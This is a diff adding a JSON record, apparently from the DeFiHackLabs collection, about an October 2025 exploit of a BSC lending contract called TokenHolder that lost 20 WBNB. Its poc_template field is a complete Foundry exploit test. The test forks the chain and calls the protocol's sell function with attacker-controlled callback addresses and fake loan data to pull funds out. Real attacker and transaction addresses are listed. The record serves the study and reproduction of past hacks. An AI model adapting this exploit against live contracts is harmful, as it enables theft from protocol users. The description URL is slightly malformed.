@@ -1,0 +1,23 @@
+{
+  "id": "defihack_20251001_tokenholder",
+  "slug": "tokenholder_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "TokenHolder",
+  "attack_date": "2025-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x8c7f34436C0037742AeCf047e06fD4B27Ad01117#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : 20 WBNB\n// Attacker : https://bscscan.com/address/0x3fee6d8aaea76d06cf1ebeaf6b186af215f14088\n// Attack Contract : https://bscscan.com/address/0xe82Fc275B0e3573115eaDCa465f85c4F96A6c631\n// Vulnerable Contract : https://bscscan.com/address/0x8c7f34436C0037742AeCf047e06fD4B27Ad01117\n// Attack Tx : https://bscscan.com/tx/0xc291d70f281dbb6976820fbc4dbb3cfcf56be7bf360f2e823f339af4161f64c6\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x8c7f34436C0037742AeCf047e06fD4B27Ad01117#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : N/A\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\ncontract ExploitTemplate is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 63856735 - 1;\n    BorrowerOperationsV6 borrowerOper = BorrowerOperationsV6(0x616B36265759517AF14300Ba1dD20762241a3828);\n    address WBNB = address(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        fundingToken = WBNB;\n    }\n\n    function testExploit() public balanceLog {\n        uint256 loadId = 0;\n        bytes memory sellingCode = abi.encodeWithSignature(\"privilegedLoan(address,uint256)\", WBNB, 20 ether);\n        address tokenHolder = address(this);\n        address inchRouter = address(0x2EeD3DC9c5134C056825b12388Ee9Be04E522173);\n        address integratorFeeAddress = address(this);\n        address whitelistedDex = address(this);\n        borrowerOper.sell(loadId, sellingCode, tokenHolder, inchRouter, integratorFeeAddress, whitelistedDex);\n    }\n\n    function loans(uint256 arg0) public returns(Loan memory) {\n        Collateral memory c = Collateral(WBNB, 0, 0, false, 0, 0, 0);\n        Loan memory l = Loan(0, 0, c, 0, 0, address(this), 0);\n        return l;\n    }\n\n    function repayLoan(uint256 loadId, bool payInStablecoin) public {}\n\n    function privilegedLoan(address flashLoanToken, uint256 amount) public {}\n}\n\nstruct Loan {\n    uint256 id;\n    uint256 amount;\n    Collateral collateral;\n    uint256 collateralAmount;\n    uint256 timestamp;\n    address borrower;\n    uint256 userPaid;\n}\n\n\nstruct Collateral {\n    address collateralAddress;\n    uint256 maxLendPerToken;\n    uint256 interestRate;\n    bool active;\n    uint256 minAmount;\n    uint256 maxExposure;\n    uint256 currentExposure;\n}\n\ninterface BorrowerOperationsV6 {\n    function sell(uint256 loanId, bytes calldata sellingCode, address tokenHolder, address inchRouter, address integratorFeeAddress, address whitelistedDex) external payable;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-10/TokenHolder_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "20 WBNB"
+  }
+}
